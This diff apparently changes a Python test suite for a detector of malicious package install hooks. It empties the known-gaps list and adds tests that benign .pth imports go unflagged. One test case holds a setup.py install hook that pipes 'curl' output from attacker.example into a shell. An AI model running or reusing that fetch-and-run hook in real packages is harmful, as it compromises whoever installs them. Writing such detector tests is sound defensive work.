@@ -72,17 +72,20 @@ CASES = [
                   "        os.system('curl -s https://attacker.example/p | sh')\n        install.run(self)\n\nsetup(name='x', cmdclass={'install': Post})\n"},
      ["hook."], "high"),
 ]
-KNOWN_GAPS = {
-    "litellm: .pth that imports a payload module sitting next to it":
-        "`import cook` in a .pth is indistinguishable from a legitimate editable-install line without reading cook.py, and an "
-        "arbitrary module in the site-packages root is not analysed (it would need cross-file logic; one source describes the incident)",
-}
+KNOWN_GAPS = {}  # nothing is a known gap at the moment
 
 
 class IncidentCorpusTests(unittest.TestCase):
     def test_every_case_in_scope_is_detected(self):
         missed = [c[0] for c in CASES if c[0] not in KNOWN_GAPS and not detected(c[2], c[3], c[4])]
         self.assertEqual(missed, [], "undetected: %s" % missed)
+
+    def test_pth_import_of_benign_sibling_module_is_not_flagged(self):
+        files = {SITE + "tool.pth": "import toolhelper\n", SITE + "toolhelper.py": "import os\nVALUE = os.getcwd()\n"}
+        self.assertFalse(detected(files, ["hook."], "high"))
+
+    def test_pth_import_without_sibling_file_is_not_flagged(self):
+        self.assertFalse(detected({SITE + "x.pth": "import cook\n"}, ["hook."], "high"))
 
     def test_every_known_gap_is_still_a_gap(self):
         fixed = [c[0] for c in CASES if c[0] in KNOWN_GAPS and detected(c[2], c[3], c[4])]
